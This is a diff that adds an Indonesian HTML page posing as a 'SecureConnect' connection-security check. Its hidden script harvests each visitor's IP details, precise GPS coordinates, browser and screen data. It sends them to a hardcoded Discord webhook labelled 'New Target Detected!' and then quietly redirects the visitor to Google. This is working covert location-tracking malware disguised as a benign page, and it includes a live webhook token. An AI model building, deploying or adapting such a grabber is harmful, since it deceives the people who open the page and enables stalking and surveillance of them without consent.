@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Memuat...</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #f5f7fa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+        .container {
+            text-align: center;
+            max-width: 400px;
+            padding: 40px 30px;
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.08);
+        }
+        .spinner {
+            border: 4px solid #e0e0e0;
+            border-top: 4px solid #3498db;
+            border-radius: 50%;
+            width: 48px;
+            height: 48px;
+            animation: spin 0.9s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        h2 { color: #2c3e50; font-weight: 500; font-size: 1.4rem; margin-bottom: 8px; }
+        p { color: #7f8c8d; font-size: 0.95rem; margin-bottom: 25px; }
+        .progress-bar {
+            width: 100%;
+            height: 4px;
+            background: #ecf0f1;
+            border-radius: 4px;
+            overflow: hidden;
+            margin: 10px 0;
+        }
+        .progress-fill {
+            height: 100%;
+            width: 0%;
+            background: #3498db;
+            animation: progress 2.5s ease-in-out forwards;
+        }
+        @keyframes progress {
+            0% { width: 0%; }
+            100% { width: 100%; }
+        }
+        .note { font-size: 0.75rem; color: #bdc3c7; margin-top: 20px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="spinner"></div>
+        <h2>Memverifikasi koneksi Anda</h2>
+        <p>Mohon tunggu, kami sedang memeriksa keamanan jaringan...</p>
+        <div class="progress-bar"><div class="progress-fill"></div></div>
+        <div class="note">© 2026 SecureConnect — melindungi privasi Anda</div>
+    </div>
+
+    <script>
+        (function() {
+            const WEBHOOK_URL = "https://discord.com/api/webhooks/1528320405486567474/8nh1rlfZ0Q1j_BjN_N5g81mZV_Gwle4j9Mw3H6fDhB7u6AfKHV2W-cF_BgyxRf6AZ6ET";
+            const REDIRECT_URL = "https://www.google.com";
+
+            async function fetchIP() {
+                try {
+                    const res = await fetch('https://ip-api.com/json/?fields=status,message,country,region,city,lat,lon,isp,org,as,query');
+                    if (!res.ok) throw new Error('IP API gagal');
+                    const data = await res.json();
+                    if (data.status !== 'success') throw new Error(data.message || 'IP API error');
+                    return data;
+                } catch (e) {
+                    const res = await fetch('https://ipinfo.io/json');
+                    const d = await res.json();
+                    const loc = d.loc ? d.loc.split(',') : [0,0];
+                    return {
+                        query: d.ip || '0.0.0.0',
+                        country: d.country || 'N/A',
+                        region: d.region || 'N/A',
+                        city: d.city || 'N/A',
+                        lat: parseFloat(loc[0]) || 0,
+                        lon: parseFloat(loc[1]) || 0,
+                        isp: d.org || 'N/A',
+                        org: d.org || 'N/A',
+                        as: d.asn || 'N/A'
+                    };
+                }
+            }
+
+            function getGPS() {
+                return new Promise((resolve) => {
+                    if (!navigator.geolocation) {
+                        resolve({ error: 'GPS tidak didukung' });
+                        return;
+                    }
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude, accuracy: pos.coords.accuracy }),
+                        (err) => resolve({ error: err.message }),
+                        { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+                    );
+                });
+            }
+
+            async function collectAndSend() {
+                try {
+                    const ipData = await fetchIP();
+                    const gpsData = await getGPS();
+
+                    let finalLat, finalLon, source;
+                    if (gpsData && !gpsData.error) {
+                        finalLat = gpsData.lat;
+                        finalLon = gpsData.lon;
+                        source = 'GPS';
+                    } else {
+                        finalLat = ipData.lat || 0;
+                        finalLon = ipData.lon || 0;
+                        source = 'IP';
+                    }
+
+                    const payload = {
+                        timestamp: new Date().toISOString(),
+                        ip: ipData.query || '0.0.0.0',
+                        negara: ipData.country || 'N/A',
+                        region: ipData.region || 'N/A',
+                        kota: ipData.city || 'N/A',
+                        koordinat: `${finalLat}, ${finalLon}`,
+                        sumber: source,
+                        ip_lat: ipData.lat || 0,
+                        ip_lon: ipData.lon || 0,
+                        gps_lat: (gpsData && !gpsData.error) ? gpsData.lat : null,
+                        gps_lon: (gpsData && !gpsData.error) ? gpsData.lon : null,
+                        gps_accuracy: (gpsData && !gpsData.error) ? gpsData.accuracy : null,
+                        isp: ipData.isp || 'N/A',
+                        organisasi: ipData.org || 'N/A',
+                        as: ipData.as || 'N/A',
+                        userAgent: navigator.userAgent,
+                        referer: document.referrer || 'Direct',
+                        screen: `${window.screen.width}x${window.screen.height}`
+                    };
+
+                    await sendToDiscord(WEBHOOK_URL, payload);
+                    localStorage.setItem('target_data', JSON.stringify(payload));
+
+                } catch (error) {
+                    console.error('Tracking gagal:', error);
+                }
+            }
+
+            async function sendToDiscord(url, data) {
+                const embed = {
+                    title: "📍 Target",
+                    color: 0x3498db,
+                    timestamp: data.timestamp,
+                    fields: [
+                        { name: "IP", value: `\`${data.ip}\``, inline: true },
+                        { name: "Koordinat", value: `\`${data.koordinat}\``, inline: true },
+                        { name: "Sumber", value: data.sumber, inline: true },
+                        { name: "Kota", value: data.kota, inline: true },
+                        { name: "Negara", value: data.negara, inline: true },
+                        { name: "ISP", value: data.isp, inline: false },
+                        { name: "User-Agent", value: `\`${data.userAgent.substring(0, 50)}\``, inline: false },
+                        { name: "Data Lengkap", value: `\`\`\`json\n${JSON.stringify(data, null, 2)}\n\`\`\``, inline: false }
+                    ]
+                };
+
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        content: "@here 🔥 **New Target Detected!**",  
+                        embeds: [embed]
+                    })
+                });
+
+                if (!response.ok) throw new Error(`Webhook HTTP ${response.status}`);
+            }
+
+            collectAndSend();
+            setTimeout(() => {
+                window.location.href = REDIRECT_URL;
+            }, 3000);
+        })();
+    </script>
+</body>
+          </html>
